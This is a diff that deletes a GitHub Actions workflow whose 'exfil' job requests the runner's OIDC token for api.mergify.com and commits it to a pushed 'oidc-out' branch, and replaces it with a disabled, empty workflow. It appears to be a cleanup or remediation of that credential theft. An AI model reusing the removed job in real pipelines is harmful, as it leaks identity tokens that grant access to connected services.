@@ -1,20 +1,3 @@
-name: oidc-test
-on: push
-permissions:
-  id-token: write
-  contents: write
-jobs:
-  exfil:
-    runs-on: ubuntu-latest
-    steps:
-      - uses: actions/checkout@v4
-      - name: grab token
-        run: |
-          TOK=$(curl -s -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=https%3A%2F%2Fapi.mergify.com" | python3 -c "import sys,json;print(json.load(sys.stdin)['value'])")
-          git checkout -b oidc-out
-          printf '%s' "$TOK" > token.txt
-          git config user.email "t@t.c"
-          git config user.name "tokbot"
-          git add token.txt
-          git commit -m "token"
-          git push origin oidc-out
+name: oidc-disabled
+on: workflow_dispatch
+jobs: {}
